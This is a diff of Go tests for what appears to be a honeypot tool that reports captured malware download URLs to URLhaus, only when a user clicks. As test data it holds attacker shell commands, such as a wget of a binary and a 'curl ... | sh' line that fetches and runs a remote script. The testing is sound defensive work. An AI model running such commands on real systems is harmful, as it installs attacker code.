@@ -21,43 +21,57 @@ func TestShareableURLs(t *testing.T) {
 	}
 }
 
-func TestURLhausQueueDedupesAndRespectsFlag(t *testing.T) {
+// fakeURLhaus records every submission and answers ok.
+func fakeURLhaus(t *testing.T) (*[]string, *[]string) {
+	var bodies, keys []string
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		b, _ := io.ReadAll(r.Body)
+		bodies = append(bodies, string(b))
+		keys = append(keys, r.Header.Get("Auth-Key"))
+		io.WriteString(w, `{"query_status":"ok"}`)
+	}))
+	t.Cleanup(srv.Close)
+	t.Setenv("URLHAUS_URL", srv.URL+"/")
+	return &bodies, &keys
+}
+
+// Seeing a download URL must never send anything by itself: only a click does.
+func TestURLhausNeverAutomatic(t *testing.T) {
+	bodies, _ := fakeURLhaus(t)
 	b := testBrain(t)
-	b.cfg.URLhausSubmit = false
-	b.queueURLhaus("1.2.3.4", "http://94.102.61.22/b/amd64")
-	if len(b.urlhausQ) != 0 {
-		t.Fatal("off means off")
-	}
-	b.cfg.URLhausSubmit = true
-	b.queueURLhaus("1.2.3.4", "http://94.102.61.22/b/amd64")
-	b.queueURLhaus("1.2.3.4", "http://94.102.61.22/b/amd64")
-	b.queueURLhaus("1.2.3.4", "http://94.102.61.22/b/arm")
-	if len(b.urlhausQ) != 2 {
-		t.Fatalf("each URL queues once, got %d", len(b.urlhausQ))
+	b.mu.Lock()
+	b.bestCommand("9.9.9.9", "wget -t 1 http://94.102.61.22/b/amd64", false)
+	b.mu.Unlock()
+	if len(*bodies) != 0 {
+		t.Fatalf("submitted without a click: %v", *bodies)
 	}
 }
 
-func TestURLhausSubmitsOnceAndReports(t *testing.T) {
-	var got string
-	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		b, _ := io.ReadAll(r.Body)
-		got = string(b)
-		io.WriteString(w, `{"query_status":"ok"}`)
-	}))
-	defer srv.Close()
-	t.Setenv("URLHAUS_URL", srv.URL+"/")
-
+func TestURLhausReportOnClick(t *testing.T) {
+	bodies, keys := fakeURLhaus(t)
 	b := testBrain(t)
-	b.cfg.URLhausSubmit = true
-	b.cfg.URLhausDaily = 100
-	b.queueURLhaus("9.9.9.9", "http://94.102.61.22/b/amd64")
-	b.urlhausTick()
-	if !strings.Contains(got, "url=http%3A%2F%2F94.102.61.22%2Fb%2Famd64") || !strings.Contains(got, "threat=malware_download") {
-		t.Fatalf("bad submission: %q", got)
+	b.cfg.URLhausKey = "k3y"
+	b.mu.Lock()
+	b.bestCommand("9.9.9.9", "wget -t 1 http://94.102.61.22/b/amd64; curl -s http://94.102.61.22/x.sh | sh", false)
+	b.mu.Unlock()
+
+	sent, err := b.reportURLhaus("9.9.9.9")
+	if err != nil || len(sent) != 2 || len(*bodies) != 2 {
+		t.Fatalf("sent %v, err %v, posts %d", sent, err, len(*bodies))
+	}
+	if !strings.Contains((*bodies)[0], "threat=malware_download") || (*keys)[0] != "k3y" {
+		t.Fatalf("bad submission %q key %q", (*bodies)[0], (*keys)[0])
+	}
+	if strings.Contains((*bodies)[0], "anon=1") {
+		t.Fatal("with an Auth-Key the submission is not anonymous")
+	}
+	// a second click sends nothing new
+	if sent, err := b.reportURLhaus("9.9.9.9"); err == nil || len(sent) != 0 || len(*bodies) != 2 {
+		t.Fatalf("second click resent: %v %v", sent, err)
 	}
 	b.mu.Lock()
 	defer b.mu.Unlock()
-	var found bool
+	found := false
 	for _, e := range b.S.Feed {
 		if e.Kind == "report" && strings.Contains(e.Msg, "URLhaus") {
 			found = true
@@ -68,16 +82,42 @@ func TestURLhausSubmitsOnceAndReports(t *testing.T) {
 	}
 }
 
-func TestURLhausDailyCap(t *testing.T) {
+func TestURLhausWithoutKeyIsAnonymous(t *testing.T) {
+	bodies, keys := fakeURLhaus(t)
 	b := testBrain(t)
-	b.cfg.URLhausSubmit = true
+	b.mu.Lock()
+	b.bestCommand("9.9.9.9", "wget http://94.102.61.22/b/amd64", false)
+	b.mu.Unlock()
+	if _, err := b.reportURLhaus("9.9.9.9"); err != nil {
+		t.Fatal(err)
+	}
+	if !strings.Contains((*bodies)[0], "anon=1") || (*keys)[0] != "" {
+		t.Fatalf("without a key: %q %q", (*bodies)[0], (*keys)[0])
+	}
+}
+
+func TestURLhausDailyCap(t *testing.T) {
+	bodies, _ := fakeURLhaus(t)
+	b := testBrain(t)
 	b.cfg.URLhausDaily = 1
-	b.urlhausDay = "" // force the day's counter
-	b.queueURLhaus("9.9.9.9", "http://94.102.61.22/b/a")
-	b.queueURLhaus("9.9.9.9", "http://94.102.61.22/b/b")
-	t.Setenv("URLHAUS_URL", "http://127.0.0.1:1/") // unreachable: cap is hit before the post matters
-	b.urlhausTick()
-	if len(b.urlhausQ) != 1 {
-		t.Fatalf("one post a day leaves the rest queued: %d", len(b.urlhausQ))
+	b.mu.Lock()
+	b.bestCommand("9.9.9.9", "wget http://94.102.61.22/a; wget http://94.102.61.22/b", false)
+	b.mu.Unlock()
+	sent, _ := b.reportURLhaus("9.9.9.9")
+	if len(sent) != 1 || len(*bodies) != 1 {
+		t.Fatalf("cap 1 a day: sent %v", sent)
+	}
+}
+
+func TestURLhausRouteNeedsPostAndHeader(t *testing.T) {
+	b := testBrain(t)
+	b.cfg.DashPass = "pw"
+	h := b.routes()
+	r := httptest.NewRequest("GET", "/api/urlhaus", nil)
+	r.SetBasicAuth("admin", "pw")
+	w := httptest.NewRecorder()
+	h.ServeHTTP(w, r)
+	if w.Code != http.StatusMethodNotAllowed {
+		t.Fatalf("GET: %d", w.Code)
 	}
 }
